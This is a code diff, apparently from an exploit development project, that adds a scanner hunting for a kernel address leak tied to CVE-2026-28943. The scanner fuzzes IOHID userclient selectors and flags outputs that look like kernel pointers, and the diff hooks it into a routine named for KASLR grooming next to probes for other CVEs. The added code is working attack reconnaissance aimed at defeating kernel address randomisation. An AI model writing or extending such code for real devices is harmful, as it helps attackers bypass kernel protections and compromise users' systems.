@@ -1001,6 +1001,72 @@ static void iohid_prop_probe(void)
     printf("[i] 28943: prop probe done\n");
 }
 
+// ===== CVE-2026-28943 round 2: IOHID userclient selector scan =====
+// Registry props had no pointers. The fix removed a kernel address from a
+// "report descriptor" log path -- likely a userclient selector returns the
+// descriptor buffer address in its output struct. Scan selectors 0..63 on
+// every openable IOHID userclient type, dump kernel-range qwords.
+static BOOL qword_is_kptr(uint64_t v)
+{
+    return (v >= 0xfffffff000000000ULL && v < 0xffffffff00000000ULL) ||
+           (v >= 0xfffffe0000000000ULL && v < 0xfffffe8000000000ULL);
+}
+
+static void iohid_uc_scan(void)
+{
+    const char *classes[] = {"IOHIDEventService", "IOHIDInterface", "IOHIDDevice",
+                             "IOHIDEventDriver", "IOHIDResource"};
+    int hits = 0;
+    for (int c = 0; c < 5; c++) {
+        io_iterator_t it = 0;
+        if (IOServiceGetMatchingServices(kIOMainPortDefault,
+                IOServiceMatching(classes[c]), &it) != KERN_SUCCESS) continue;
+        io_service_t s;
+        int cnt = 0;
+        while ((s = IOIteratorNext(it)) != IO_OBJECT_NULL && cnt < 6) {
+            cnt++;
+            for (uint32_t t = 0; t < 4; t++) {
+                io_connect_t conn = MACH_PORT_NULL;
+                if (IOServiceOpen(s, mach_task_self(), t, &conn) != KERN_SUCCESS || !conn)
+                    continue;
+                uint8_t in[0x200]; memset(in, 0, sizeof(in));
+                uint8_t out[0x400];
+                for (uint32_t sel = 0; sel < 64; sel++) {
+                    size_t outSize = sizeof(out);
+                    kern_return_t kr = IOConnectCallStructMethod(conn, sel,
+                                                in, sizeof(in), out, &outSize);
+                    if (kr != KERN_SUCCESS) continue;
+                    // scan output for kernel pointers
+                    for (size_t i = 0; i + 8 <= outSize; i += 8) {
+                        uint64_t v; memcpy(&v, out + i, 8);
+                        if (qword_is_kptr(v)) {
+                            printf("[i] 28943u HIT %s#%d t%u sel%u off%zu = 0x%llx (outSize=0x%zx)\n",
+                                   classes[c], cnt, t, sel, i, v, outSize);
+                            hits++;
+                        }
+                    }
+                    // also scalar methods
+                    uint64_t so[16]; uint32_t sc = 16;
+                    kr = IOConnectCallScalarMethod(conn, sel, NULL, 0, so, &sc);
+                    if (kr == KERN_SUCCESS) {
+                        for (uint32_t i = 0; i < sc; i++) {
+                            if (qword_is_kptr(so[i])) {
+                                printf("[i] 28943u HIT-S %s#%d t%u sel%u[%u] = 0x%llx\n",
+                                       classes[c], cnt, t, sel, i, so[i]);
+                                hits++;
+                            }
+                        }
+                    }
+                }
+                IOServiceClose(conn);
+            }
+            IOObjectRelease(s);
+        }
+        IOObjectRelease(it);
+    }
+    printf("[i] 28943u: uc scan done hits=%d\n", hits);
+}
+
 // ===== CVE-2026-28951 reachability: mount/fs_snapshot probes =====
 // mount_common 18.7.9 fix: on MNT_UPDATE of a mount with MNT_SNAPSHOT
 // (0x40000000), force flags bits 0x200018 (NOSUID|NODEV|IGNORE_OWNERSHIP)
@@ -1338,6 +1404,7 @@ static void groom_kaslr_probe(void)
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
         oursword_open_log();
         iohid_prop_probe();
+        iohid_uc_scan();
         mount_probe();
         ave_raw_probes();
         ipv6_recon();
